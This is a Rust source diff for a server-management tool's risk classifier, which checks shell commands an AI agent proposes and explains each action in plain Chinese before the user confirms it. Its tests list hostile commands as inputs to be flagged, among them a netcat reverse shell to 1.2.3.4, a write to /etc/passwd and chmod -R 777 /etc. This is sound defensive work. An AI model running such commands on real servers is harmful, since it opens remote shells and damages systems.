@@ -1,5 +1,7 @@
-//! Shell command risk classification and safe-identifier validation.
+//! Shell command risk classification (allowlist-first), plain-Chinese confirmation
+//! explanations, and safe-identifier validation.
 
+use crate::agent::tools::ToolInvocation;
 use regex::Regex;
 use std::sync::LazyLock;
 
@@ -7,6 +9,13 @@ use std::sync::LazyLock;
 pub enum RiskLevel {
     Normal,
     High,
+}
+
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct PlainRiskExplain {
+    pub effect: String,
+    pub impact: String,
+    pub reversible: String,
 }
 
 static HIGH_RISK_RULES: LazyLock<Vec<(Regex, &'static str)>> = LazyLock::new(|| {
@@ -53,17 +62,251 @@ static HIGH_RISK_RULES: LazyLock<Vec<(Regex, &'static str)>> = LazyLock::new(|| 
         .collect()
 });
 
-/// Classify an arbitrary shell command; returns matched human-readable reasons.
+static SHELL_OBFUSCATION_RULES: LazyLock<Vec<(Regex, &'static str)>> = LazyLock::new(|| {
+    let rules: &[(&str, &'static str)] = &[
+        (r"\$\(|`", "包含子命令替换 ($(...) / 反引号)，需仔细核对实际执行内容"),
+        (r"(^|[^2])>>?\s*/", "包含写入系统绝对路径文件的重定向 (>)"),
+    ];
+    rules
+        .iter()
+        .map(|(p, why)| (Regex::new(p).expect("valid obf regex"), *why))
+        .collect()
+});
+
+/// Strict allowlist of common read/inspection & routine single-action commands allowed at Normal risk
+/// (still requires user confirmation before running!). Anything outside this list escalates to High.
+const NORMAL_SAFE_PREFIXES: &[&str] = &[
+    "ls",
+    "ll",
+    "pwd",
+    "df",
+    "du",
+    "free",
+    "uptime",
+    "ps",
+    "top",
+    "head",
+    "tail",
+    "cat",
+    "wc",
+    "grep",
+    "egrep",
+    "fgrep",
+    "rg",
+    "stat",
+    "file",
+    "lsblk",
+    "ip",
+    "ss",
+    "netstat",
+    "dig",
+    "nslookup",
+    "ping",
+    "curl",
+    "whoami",
+    "id",
+    "uname",
+    "date",
+    "hostnamectl",
+    "journalctl",
+    "dmesg",
+    "systemctl",
+    "service",
+    "docker",
+    "nginx",
+    "certbot",
+    "apt-get",
+    "apt",
+    "dnf",
+    "yum",
+    "rm",
+    "kill",
+    "mkdir",
+    "touch",
+    "cp",
+    "mv",
+    "find",
+    "sort",
+    "uniq",
+    "awk",
+    "cut",
+    "tr",
+    "echo",
+    "printf",
+];
+
+fn is_allowlisted_segment(seg: &str) -> bool {
+    let mut parts = seg.trim().split_whitespace();
+    let Some(mut first) = parts.next() else {
+        return true;
+    };
+    if first == "sudo" {
+        for tok in parts.by_ref() {
+            if tok.starts_with('-') {
+                continue;
+            }
+            first = tok;
+            break;
+        }
+    }
+    let bin = first.rsplit('/').next().unwrap_or(first);
+    if !NORMAL_SAFE_PREFIXES.contains(&bin) {
+        return false;
+    }
+    // Disallow `find -exec` / `curl -o` / `apt remove|purge` at Normal tier
+    let lower = seg.to_ascii_lowercase();
+    if bin == "find" && (lower.contains("-exec") || lower.contains("-ok")) {
+        return false;
+    }
+    if matches!(bin, "apt" | "apt-get" | "dnf" | "yum")
+        && (lower.contains("remove") || lower.contains("purge") || lower.contains("erase"))
+    {
+        return false;
+    }
+    if bin == "curl" && (lower.contains(" -o ") || lower.contains(" --output") || lower.contains(" -O")) {
+        return false;
+    }
+    true
+}
+
+/// Allowlist-first shell command classifier:
+/// 1. Matches explicit destructive/dangerous patterns -> `High`.
+/// 2. Checks shell obfuscation/redirection patterns -> `High`.
+/// 3. Splits simple pipe/chain segments and checks every command against `NORMAL_SAFE_PREFIXES`;
+///    any unrecognized command escalates to `High` (requiring two-click confirmation).
 pub fn classify_command(cmd: &str) -> (RiskLevel, Vec<&'static str>) {
-    let reasons: Vec<&'static str> = HIGH_RISK_RULES
+    let mut reasons: Vec<&'static str> = HIGH_RISK_RULES
         .iter()
         .filter(|(re, _)| re.is_match(cmd))
         .map(|(_, why)| *why)
         .collect();
+
+    for (re, why) in SHELL_OBFUSCATION_RULES.iter() {
+        if re.is_match(cmd) && !reasons.contains(why) {
+            reasons.push(*why);
+        }
+    }
+
+    if reasons.is_empty() {
+        let all_allowed = cmd
+            .split(|c| matches!(c, '|' | ';'))
+            .flat_map(|chunk| chunk.split("&&"))
+            .flat_map(|chunk| chunk.split("||"))
+            .all(is_allowlisted_segment);
+        if !all_allowed {
+            reasons.push("命令不在常规安全白名单内，系统已自动升级为高危确认");
+        }
+    }
+
     if reasons.is_empty() {
         (RiskLevel::Normal, reasons)
     } else {
         (RiskLevel::High, reasons)
+    }
+}
+
+/// Generates plain-Chinese confirmation fields ("会做什么 / 对业务影响 / 能否撤销") for any
+/// confirmed tool invocation so non-IT users understand every action before clicking confirm.
+pub fn explain_invocation(inv: &ToolInvocation, command: &str) -> PlainRiskExplain {
+    match inv {
+        ToolInvocation::ContainerAction { container, action, .. } => match action.as_str() {
+            "start" => PlainRiskExplain {
+                effect: format!("启动已停止的容器应用「{}」。", container),
+                impact: "无负面影响：仅拉起当前未运行的程序，预计 5~15 秒恢复服务。".into(),
+                reversible: "可撤销：随时可停止该容器，不修改业务数据。".into(),
+            },
+            "stop" => PlainRiskExplain {
+                effect: format!("停止正在运行的容器应用「{}」。", container),
+                impact: format!("依赖「{}」的网站或接口将暂停访问，直到再次启动。", container),
+                reversible: "可撤销：随时可再次启动，不会删除容器和数据卷。".into(),
+            },
+            _ => PlainRiskExplain {
+                effect: format!("重启容器应用「{}」以重新加载运行状态。", container),
+                impact: format!("「{}」将短暂中断约 5~20 秒，随后自动恢复。", container),
+                reversible: "可撤销：不修改配置文件和持久数据。".into(),
+            },
+        },
+        ToolInvocation::ComposeAction { project, action, .. } => match action.as_str() {
+            "start" => PlainRiskExplain {
+                effect: format!("拉起应用组「{}」下的全部组件。", project),
+                impact: "无负面影响：将恢复该应用组的对外服务。".into(),
+                reversible: "可撤销：随时可停止应用组，不改动数据。".into(),
+            },
+            "stop" => PlainRiskExplain {
+                effect: format!("停止应用组「{}」下的全部组件。", project),
+                impact: format!("应用组「{}」对应的网站和后台将暂停服务。", project),
+                reversible: "可撤销：随时可一键重新启动，不会删除数据卷。".into(),
+            },
+            _ => PlainRiskExplain {
+                effect: format!("重启应用组「{}」下的全部组件。", project),
+                impact: format!("应用组「{}」将短暂中断约 10~30 秒后恢复。", project),
+                reversible: "可撤销：不修改业务数据与镜像。".into(),
+            },
+        },
+        ToolInvocation::ServiceAction { unit, action, .. } => match action.as_str() {
+            "start" => PlainRiskExplain {
+                effect: format!("启动系统后台服务「{}」。", unit),
+                impact: "无负面影响：仅启动未运行的系统服务。".into(),
+                reversible: "可撤销：随时可停止该服务。".into(),
+            },
+            "stop" => PlainRiskExplain {
+                effect: format!("停止系统后台服务「{}」。", unit),
+                impact: format!("依赖「{}」的功能将停止工作。", unit),
+                reversible: "可撤销：可随时重新启动服务。".into(),
+            },
+            _ => PlainRiskExplain {
+                effect: format!("重启系统后台服务「{}」。", unit),
+                impact: format!("服务「{}」将短暂中断数秒后恢复。", unit),
+                reversible: "可撤销：不修改业务数据。".into(),
+            },
+        },
+        ToolInvocation::DeleteServer { alias } => PlainRiskExplain {
+            effect: format!("从 PrismDock 监控列表和本机 ~/.ssh/config 移除服务器「{}」。", alias),
+            impact: "不影响远端服务器运行，但本机将停止监控该节点。".into(),
+            reversible: "可撤销：配置与专属私钥会移入本地回收站，可立即点击「撤销移除」恢复。".into(),
+        },
+        ToolInvocation::StartBackgroundJob { reason, .. } => PlainRiskExplain {
+            effect: if reason.trim().is_empty() {
+                "在服务器上以独立后台任务方式运行较耗时命令（如系统更新或大文件清理）。".into()
+            } else {
+                format!("后台长任务：{}", reason.trim())
+            },
+            impact: "任务在远端独立运行，断开 SSH 也不会中断，期间可能占用一定 CPU/网络带宽。".into(),
+            reversible: "取决于具体命令内容；请展开下方底层命令核对后再确认。".into(),
+        },
+        ToolInvocation::RunShell { reason, .. } => {
+            let lower = command.to_ascii_lowercase();
+            let effect = if !reason.trim().is_empty() {
+                reason.trim().to_string()
+            } else if lower.contains("nginx") && lower.contains("reload") {
+                "重新加载 Nginx 网站配置（不中断现有连接）。".into()
+            } else if lower.contains("apt") || lower.contains("dnf") || lower.contains("yum") {
+                "执行系统软件包管理操作。".into()
+            } else {
+                "在远端服务器上执行自定义命令行操作。".into()
+            };
+            let (risk, _) = classify_command(command);
+            let impact = if risk == RiskLevel::High {
+                "可能修改系统配置、删除文件或影响线上服务，请务必展开下方底层命令核实！".into()
+            } else {
+                "常规维护或查询操作，通常对线上业务影响很小或短暂。".into()
+            };
+            let reversible = if risk == RiskLevel::High {
+                "部分高危改动可能难以直接撤销，建议确认已有备份或由服务商操作。".into()
+            } else {
+                "常规操作，影响范围可控。".into()
+            };
+            PlainRiskExplain {
+                effect,
+                impact,
+                reversible,
+            }
+        }
+        _ => PlainRiskExplain {
+            effect: inv.title(),
+            impact: "只读或低影响操作。".into(),
+            reversible: "无需撤销。".into(),
+        },
     }
 }
 
@@ -121,12 +364,28 @@ mod tests {
             "chmod -R 777 /etc",
             "crontab -r",
             "echo x > /etc/passwd",
+            // New allowlist-first escalations (P6)
+            "python3 -c 'import os; os.system(\"id\")'",
+            "sed -i 's/a/b/' /etc/nginx/nginx.conf",
+            "nc -e /bin/sh 1.2.3.4 4444",
+            "ls $(whoami)",
+            "apt-get purge nginx",
         ] {
             let (lvl, why) = classify_command(cmd);
             assert_eq!(lvl, RiskLevel::High, "should be high: {cmd}");
             assert!(!why.is_empty());
         }
-        for cmd in ["ls -la", "df -h", "docker ps", "rm file.txt", "rm -f a.log", "kill -9 1234", "systemctl status nginx", "cat /etc/os-release"] {
+        for cmd in [
+            "ls -la",
+            "df -h",
+            "docker ps",
+            "rm file.txt",
+            "rm -f a.log",
+            "kill -9 1234",
+            "systemctl status nginx",
+            "cat /etc/os-release",
+            "nginx -t && systemctl reload nginx",
+        ] {
             assert_eq!(classify_command(cmd).0, RiskLevel::Normal, "should be normal: {cmd}");
         }
     }
